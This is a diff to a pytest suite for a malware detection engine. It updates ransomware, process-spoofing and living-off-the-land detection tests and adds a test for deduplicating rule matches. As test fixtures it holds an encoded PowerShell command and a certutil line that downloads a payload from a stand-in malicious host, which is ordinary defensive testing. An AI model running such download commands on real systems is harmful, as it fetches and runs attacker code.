@@ -711,7 +711,8 @@ class TestDetectionRules:
         )
 
         result = await detection_engine._check_process_identity_spoofing(node, datetime.now())
-        assert result is True
+        assert result['detected'] is True
+        assert 'details' in result
 
     @pytest.mark.asyncio
     async def test_check_ransom_note_creation(self, detection_engine):
@@ -733,7 +734,8 @@ class TestDetectionRules:
         node.command_line = 'powershell.exe -encodedcommand JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAA='
 
         result = await detection_engine._check_lotl_tool_abuse(node, datetime.now())
-        assert result is True
+        assert result['detected'] is True
+        assert 'details' in result
 
     @pytest.mark.asyncio
     async def test_check_lotl_tool_abuse_certutil(self, detection_engine):
@@ -744,7 +746,8 @@ class TestDetectionRules:
         node.command_line = 'certutil.exe -urlcache -f http://malicious.com/payload.exe'
 
         result = await detection_engine._check_lotl_tool_abuse(node, datetime.now())
-        assert result is True
+        assert result['detected'] is True
+        assert 'details' in result
 
     @pytest.mark.asyncio
     async def test_check_tor_connection_activity(self, detection_engine):
@@ -787,6 +790,39 @@ class TestDetectionRules:
 
         result = await detection_engine._check_multiport_probing_activity(node, datetime.now())
         assert result is True
+
+    def test_no_duplicate_rule_matches(self, detection_engine):
+        """Test that duplicate rule matches are not added to the list"""
+        tree = detection_engine.process_tree
+        node = tree.add_process(pid=1234, ppid=100, name="ransomware.exe", auto_fill_parents=False)
+
+        # Add the same rule match multiple times
+        details1 = {'file_path': 'C:\\test1.encrypted', 'entropy': 7.9}
+        details2 = {'file_path': 'C:\\test2.encrypted', 'entropy': 7.8}
+        details3 = {'file_path': 'C:\\test3.encrypted', 'entropy': 7.95}
+
+        detection_engine._add_rule_match(node, 'rapid_file_encryption', details1)
+        assert len(node.matched_rules) == 1
+        assert node.matched_rules[0].rule.rule_id == detection_engine._rules['rapid_file_encryption'].rule_id
+
+        # Try to add the same rule again with different details
+        detection_engine._add_rule_match(node, 'rapid_file_encryption', details2)
+        assert len(node.matched_rules) == 1  # Should still be 1, not 2
+        assert node.matched_rules[0].details == details2  # Details should be updated
+
+        # Try to add the same rule a third time
+        detection_engine._add_rule_match(node, 'rapid_file_encryption', details3)
+        assert len(node.matched_rules) == 1  # Should still be 1, not 3
+        assert node.matched_rules[0].details == details3  # Details should be updated again
+
+        # Add a different rule to verify we can still add different rules
+        detection_engine._add_rule_match(node, 'ransom_note_creation', {'file_path': 'README.txt'})
+        assert len(node.matched_rules) == 2  # Now should be 2
+
+        # Verify both rules are present
+        rule_ids = [match.rule.rule_id for match in node.matched_rules]
+        assert detection_engine._rules['rapid_file_encryption'].rule_id in rule_ids
+        assert detection_engine._rules['ransom_note_creation'].rule_id in rule_ids
 
 
 class TestModuleSuspicionAnalysis:
